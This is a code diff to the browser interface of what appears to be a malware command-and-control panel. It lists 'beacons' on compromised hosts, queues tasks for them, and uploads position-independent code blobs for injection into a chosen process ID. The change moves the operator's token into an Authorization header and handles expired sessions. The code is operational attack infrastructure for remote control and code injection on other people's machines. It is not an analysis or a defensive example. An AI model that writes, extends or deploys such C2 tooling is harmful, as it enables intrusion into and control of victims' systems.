@@ -189,9 +189,16 @@ function b64decStr(b64) {
 function esc(s) { return String(s ?? '').replace(/[&<>"']/g, c => ({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c])); }
 
 async function api(path, opts = {}) {
-  const r = await fetch(path, { cache: 'no-store', ...opts });
+  const headers = { ...(opts.headers || {}) };
+  if (token) headers['Authorization'] = 'Bearer ' + token;
+  const r = await fetch(path, { cache: 'no-store', ...opts, headers });
   let j = null;
   try { j = await r.json(); } catch {}
+  if (r.status === 401 && token) {
+    token = ''; user = '';
+    sessionStorage.removeItem('c2token'); sessionStorage.removeItem('c2user');
+    showLogin();
+  }
   if (!r.ok) throw new Error((j && j.error) || ('http ' + r.status));
   return j;
 }
@@ -222,7 +229,7 @@ $('loginForm').onsubmit = async (e) => {
 };
 
 $('logoutBtn').onclick = async () => {
-  try { await api('/api/logout?token=' + encodeURIComponent(token), { method:'POST' }); } catch {}
+  try { await api('/api/logout', { method:'POST' }); } catch {}
   token = ''; user = '';
   sessionStorage.removeItem('c2token'); sessionStorage.removeItem('c2user');
   showLogin();
@@ -244,7 +251,7 @@ function setConsole(text) {
 }
 
 async function refreshBeacons() {
-  const j = await api('/api/beacons?token=' + encodeURIComponent(token));
+  const j = await api('/api/beacons');
   beacons = j.beacons || [];
   $('beaconCount').textContent = beacons.length + ' beacons';
   $('bcountBadge').textContent = beacons.length;
@@ -275,7 +282,7 @@ function selectBeacon(id) {
 }
 
 async function refreshEvents() {
-  const j = await api('/api/events?token=' + encodeURIComponent(token));
+  const j = await api('/api/events');
   const evs = j.events || [];
   const key = evs.join('\n');
   if (key === lastEventsKey) return;
@@ -309,7 +316,7 @@ async function createTask(op, arg1, arg2, label) {
   if (!selected) { logConsole('no beacon selected', '#ff5c72'); return null; }
   $('taskState').textContent = 'queuing...';
   try {
-    const j = await api('/api/task', { method:'POST', headers:{'Content-Type':'application/json'}, body: JSON.stringify({ token, beacon: selected, op, arg1: b64encStr(arg1 || ''), arg2: arg2 || '' }) });
+    const j = await api('/api/task', { method:'POST', headers:{'Content-Type':'application/json'}, body: JSON.stringify({ beacon: selected, op, arg1: b64encStr(arg1 || ''), arg2: arg2 || '' }) });
     const tid = j.task_id;
     $('taskState').textContent = `task ${tid} (${label || op}) running...`;
     logConsole(`[task ${tid}] ${label || op}`, '#7f8ea8');
@@ -319,7 +326,7 @@ async function createTask(op, arg1, arg2, label) {
 
 async function waitTask(tid, opts = {}) {
   for (let i = 0; i < 600; i++) {
-    const j = await api('/api/result?token=' + encodeURIComponent(token) + '&id=' + encodeURIComponent(tid));
+    const j = await api('/api/result?id=' + encodeURIComponent(tid));
     if (Number(j.state) === 2) {
       $('taskState').textContent = `task ${tid} done (status ${j.status})`;
       if (j.status !== 0) {
@@ -390,7 +397,7 @@ $('injectBtn').onclick = async () => {
   if (buf.length > 300000) { logConsole('PIC blob too large for single KCP message (>300000 bytes)', '#ff5c72'); return; }
   $('taskState').textContent = 'queuing...';
   try {
-    const j = await api('/api/task', { method:'POST', headers:{'Content-Type':'application/json'}, body: JSON.stringify({ token, beacon: selected, op:'inject', arg1: b64encStr(pid), arg2: b64encBytes(buf) }) });
+    const j = await api('/api/task', { method:'POST', headers:{'Content-Type':'application/json'}, body: JSON.stringify({ beacon: selected, op:'inject', arg1: b64encStr(pid), arg2: b64encBytes(buf) }) });
     const tid = j.task_id;
     $('taskState').textContent = `task ${tid} (inject pid ${pid}) running...`;
     logConsole(`[task ${tid}] inject ${f.name} (${buf.length} bytes) -> pid ${pid}`, '#7f8ea8');
@@ -406,7 +413,7 @@ $('picBtn').onclick = async () => {
   if (buf.length > 300000) { logConsole('PIC blob too large for single KCP message (>300000 bytes)', '#ff5c72'); return; }
   $('taskState').textContent = 'queuing...';
   try {
-    const j = await api('/api/task', { method:'POST', headers:{'Content-Type':'application/json'}, body: JSON.stringify({ token, beacon: selected, op:'pic', arg1: b64encBytes(buf), arg2: '' }) });
+    const j = await api('/api/task', { method:'POST', headers:{'Content-Type':'application/json'}, body: JSON.stringify({ beacon: selected, op:'pic', arg1: b64encBytes(buf), arg2: '' }) });
     const tid = j.task_id;
     $('taskState').textContent = `task ${tid} (pic ${f.name}) running...`;
     logConsole(`[task ${tid}] pic ${f.name} (${buf.length} bytes)`, '#7f8ea8');
